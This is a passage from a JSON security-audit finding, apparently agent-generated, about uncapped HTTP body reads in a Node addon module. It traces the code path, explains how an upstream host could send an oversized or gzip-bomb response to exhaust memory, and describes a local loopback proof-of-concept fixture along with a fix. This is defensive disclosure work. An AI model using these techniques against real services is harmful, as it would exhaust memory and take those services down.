this record owns the SIZE face.",
+    "root_cause": "The got-scraping/plain-fetch fallback rungs of fetchText and fetchRedirectChain and the getTMDBInfo global fetch were never wired to the repo's bounded-read doctrine: got resolves with responseType 'text' and undici buffers res.text()/res.json() entirely, so the complete auto-decompressed upstream body is accumulated in-process with no byte cap, while the 12MB FETCHER_BODY_CAP/PROXY_BUFFER_CAP/EMBED_BODY_CAP parity caps cover only the Fetcher and sibling-module paths. fetchViaFetcher additionally treats the capped rung's EGRESS_PAYLOAD_TOO_LARGE refusal (no statusCode on the error) as a network-level null, so the capped rung does not bound the ladder.",
+    "intended_behavior": "Every upstream body read in moviesdrive_v2 should be bounded at the 12MB FETCHER_BODY_CAP parity (boundedGotBuffer / counting-destroyer stream) and refuse oversized or gzip-bomb responses with an honest error instead of buffering them; a policy refusal from the capped rung must not be defeatable by silently re-dialling the same URL on an uncapped fallback rung.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 797,
+        "scope": "getFromAcToken (exported at cjs:1660, called from the resolver flow)",
+        "description": "An upstream hubcloud-family page URL is fetched via fetchText; the response body is fully upstream-controlled content."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 163,
+        "scope": "fetchViaFetcher inside the fetchText transport ladder (cjs:150-165)",
+        "description": "The capped Fetcher rung's EGRESS_PAYLOAD_TOO_LARGE refusal (Fetcher.js:426-428 sets only .code, no statusCode/status) fails the EGRESS_PRIVATE check at cjs:160, has status 0 at cjs:161, and returns null at cjs:163 — the same URL is re-dialled on the uncapped got rung."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 202,
+        "scope": "fetchText got-scraping rung (cjs:190-202)",
+        "description": "gotScraping(url, {…}) resolves with res.body = the complete auto-decompressed upstream body buffered as a string; no maxSize/responseType/byte-cap option is set anywhere in the file. Fixture-proven with a 13MB body."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 279,
+        "scope": "fetchRedirectChain got hop rung (cjs:265-279), res.body regexed at cjs:323-327",
+        "description": "Each manually-walked hop (upstream-chosen redirect targets) buffers its full auto-decompressed body in res.body with no cap."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 289,
+        "scope": "fetchRedirectChain plain-fetch fallback rung (cjs:284-289)",
+        "description": "Global undici fetch await alt.text() buffers the entire decompressed hop body with no cap."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 357,
+        "scope": "getTMDBInfo (cjs:351-357)",
+        "description": "Global fetch res.json() buffers the entire JSON body with no byte cap; host is fixed to api.themoviedb.org, so the attacker face is weaker than the hubcloud rungs but the unbounded read is identical in kind."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 190,
+        "description": "fetchText got-scraping rung cjs:190-202: no cap, return res.body at 202 (grep for maxSize/responseType in the file: none)."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 163,
+        "description": "fetchViaFetcher cjs:160-163: only EGRESS_PRIVATE is terminal; EGRESS_PAYLOAD_TOO_LARGE (no statusCode on the real Fetcher error) falls to return null → uncapped got redial."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 265,
+        "description": "fetchRedirectChain got hop rung cjs:265-279 (uncapped) and plain-fetch fallback cjs:284-289 with await alt.text() at 289; hop bodies consumed at cjs:323-327."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 357,
+        "description": "getTMDBInfo cjs:351-357: const j = await res.json() on the global fetch response — unbounded body read."
+      },
+      {
+        "file": "src/utils/Fetcher.js",
+        "line": 424,
+        "description": "The only capped rung: FETCHER_BODY_CAP = 12MB (line 22) counting destroyer on the success path (419-431) of fetchWithTimeout, which backs text() via queuedFetch (107-128); the refusal error (426-428) carries only .code."
+      },
+      {
+        "file": "src/utils/bounded-read.cjs",
+        "line": 15,
+        "description": "Repo parity bar: PROXY_BUFFER_CAP 12MB with counting destroyer (29-35); header lines 2-6 document got's 65KB gzip → 67MB in-library accumulation."
+      },
+      {
+        "file": "src/extractor/EmbedResolver.js",
+        "line": 52,
+        "description": "EMBED_BODY_CAP = 12MB — comment at line 51 names FETCHER_BODY_CAP parity (run-11 ② confirmed medium precedent)."
+      },
+      {
+        "file": "src/nuvio/anisnatch.cjs",
+        "line": 320,
+        "description": "curl maxBuffer 16MB (run-12 bound) — the repo's sibling-module bar for upstream body reads."
+      },
+      {
+        "file": "security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts/fx_u5_body.cjs",
+        "line": 41,
+        "description": "Independently re-run (twice) with cwd=/home/z/my-project/phoenix-analysis, got-scraping 4.2.1, 90s timeout: C1 token-at-END of a 13MB loopback body returned via the real exported getFromAcToken with setTransport(null) ⇒ full buffering on the uncapped rung; C2 stub Fetcher refusing with code EGRESS_PAYLOAD_TOO_LARGE consulted once, then the got rung re-downloaded the full body. Output archived at run-13/agents/verifier6/scratch/fx_u5_body.verifier6.output.txt."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "The trigger content is served by the rotating hubcloud-family upstream (or the upstream-chosen redirect-chain hops) — an external party the addon trusts for page content must respond with an oversized or gzip-bomb body (or be compromised/interposed on)."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "Single long-lived shared Node process on the small Render tier (512MB/0.1-CPU per repo doctrine) — all resolvers and module-global caches share the heap; recovery is supervisor/process restart."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An operator of (or MITM/compromise against) the rotating hubcloud-family host answers a single FROM_AC_TOKEN page or redirect-chain hop with a >12MB (or gzip-bomb) HTML body; every resolve attempt buffers the complete auto-decompressed body inside the addon's single shared process, and the capped Fetcher rung's refusal does not prevent the uncapped got rung from re-downloading the same body. Even with no transport injected (setTransport(null), fetchViaFetcher → null) the uncapped got rung is the only rung that ever runs.",
+      "payloads": [
+        "loopback http://127.0.0.1:<port>/big serving 13MiB text/html (13MB of 'A' followed by '\\nFROM_AC_TOKEN = \"tok-after-13mb\"\\n' with the marker at the END — the token is only retrievable if the whole body was buffered client-side)",
+        "stub transport throwing Error('EGRESS_PAYLOAD_TOO_LARGE: upstream body exceeded 12582912 bytes') with only .code set (exact Fetcher.js:426-428 shape — no statusCode)"
+      ],
+      "instructions": [
+        "cd /home/z/my-project/phoenix-analysis && node /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts/fx_u5_body.cjs (independent re-run, 90s timeout, got-scraping 4.2.1 from the repo's own node_modules)",
+        "C1 drives the real exported getFromAcToken (cjs:1660) against the loopback server with setTransport(null), so only the cited fetchText got-scraping rung (cjs:190-202) runs; success requires the full 13MB buffered",
+        "C2 injects the Fetcher-shaped refusal and asserts textCalls === 1 and that the got rung still re-downloaded the full body (servedBytes > 12MB cap)"
+      ],
+      "observed_result": "Re-run twice, identical: '✓ C1 got-scraping rung buffers the FULL 13MB upstream body (no cap; token at the END is found) — served=13.0MB > 12MB parity cap, buffered client-side (199ms / 218ms)' and '✓ C2 Fetcher 12MB-cap refusal (EGRESS_PAYLOAD_TOO_LARGE) routes into the uncapped got rung — full body buffered anyway — cap refusal → null (cjs status<400 mapping) → got redial buffered the full 13.0MB'; final line 'fx_u5_body: 2 passed, 0 failed', exit 0."
+    },
+    "remediation": {
+      "strategy": "Wire all three non-Fetcher rungs to the existing bounded-read doctrine at FETCHER_BODY_CAP parity: replace the direct gotScraping/global-fetch buffered reads in fetchText, fetchRedirectChain (both fallback rungs) and getTMDBInfo with boundedGotBuffer (src/utils/bounded-read.cjs) or a counting-destroyer stream capped at 12MB, and make EGRESS_PAYLOAD_TOO_LARGE terminal in fetchViaFetcher exactly like EGRESS_PRIVATE at cjs:160 so the capped rung's refusal cannot be defeated by the uncapped fallback. This is the same fix already applied to Fetcher.js (r22), EmbedResolver (run-11 ②) and anisnatch (run-12) — moviesdrive_v2 is the remaining outlier.",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "// fetchViaFetcher: make the size refusal terminal (Task 321 contract)\nif (e && (e.code === 'EGRESS_PRIVATE' || e.code === 'EGRESS_PAYLOAD_TOO_LARGE')) {\n  return { kind: 'error', status: 413, code: e.code };\n}\n// fetchText / fetchRedirectChain got rungs: cap at FETCHER_BODY_CAP parity\nconst { boundedGotBuffer } = require('../utils/bounded-read.cjs');\nconst res = await boundedGotBuffer(currentUrl, {\n  headers,\n  timeout: { request: timeout },\n  throwHttpErrors: false,\n  followRedirect: false,\n});\n// res: { statusCode, headers, body(Buffer), url } — body capped at 12MB\n// (fetchText: followRedirect:true + decode buffer to string; getTMDBInfo:\n// same bounded read, then JSON.parse(res.body))."
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "medium",
+        "reason": "No authentication or user interaction is needed and a single resolve attempt triggers the read, but the oversized body must come from the rotating hubcloud-family upstream (or the upstream-chosen redirect hops) — i.e. a third party's ordinary or compromised content — and the TMDB rung is limited to the fixed api.themoviedb.org host."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Each attempt accumulates the full auto-decompressed body in the one shared process heap (13MB demonstrated instantly and repeatable per attempt; gzip-bomb amplification of the same class documented at 65KB → 67MB in bounded-read.cjs:2-6) alongside all resolvers and module-global caches on the 512MB tier; recovery requires supervisor restart. Matches the repo's own precedent for this class: run-11 ② EmbedResolver uncapped body = medium, run-12 anisnatch/hub_extractor uncapped reads = medium."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Every cited line re-read and verified accurate (no line-number corrections needed); parity bar confirmed in bounded-read.cjs/Fetcher.js/EmbedResolver.js/anisnatch.cjs; the loopback fixture was re-run independently twice with the real installed got-scraping 4.2.1 and the module's real exported entry point, passing 2/2 both times."
+    }
+  }
+]
